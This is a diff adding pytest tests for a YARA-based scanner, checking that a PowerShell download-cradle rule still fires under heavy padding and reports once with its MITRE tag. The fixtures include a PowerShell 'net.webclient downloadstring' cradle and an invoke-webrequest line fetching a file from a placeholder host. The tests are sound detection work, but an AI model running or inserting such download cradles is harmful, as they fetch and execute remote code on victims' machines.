@@ -93,3 +93,25 @@ def test_a_few_missing_pages_are_not_an_error() -> None:
     info, errors = pdf.analyze(_page_tree([3, 100, 101], pages=1))
     assert info.page_count == 1
     assert errors == []
+
+
+_CRADLE = b"(new-object net.webclient).downloadstring('x')"
+_IWR = b"invoke-webrequest http://a.example.com/t -outfile t.bin"
+
+
+@pytest.mark.parametrize("size", [8 * MiB, 24 * MiB])
+def test_padding_does_not_switch_off_the_download_cradle(size: int) -> None:
+    pytest.importorskip("yara")
+    padding = b"invoke-webrequest " * (size // 18)
+    hits, errors = yara_scan.scan(padding + _CRADLE)
+    assert "PowerShell_DownloadString" in [h.rule for h in hits]
+    assert all(e == "yara.match: TimeoutError" for e in errors)
+
+
+@pytest.mark.parametrize("data", [_CRADLE, _IWR, _CRADLE + b"\n" + _IWR], ids=["a", "b", "both"])
+def test_the_downloader_rule_is_reported_once_under_its_name(data: bytes) -> None:
+    pytest.importorskip("yara")
+    hits, errors = yara_scan.scan(data)
+    assert [h.rule for h in hits] == ["PowerShell_DownloadString"]
+    assert hits[0].meta["mitre"] == "T1105"
+    assert errors == []
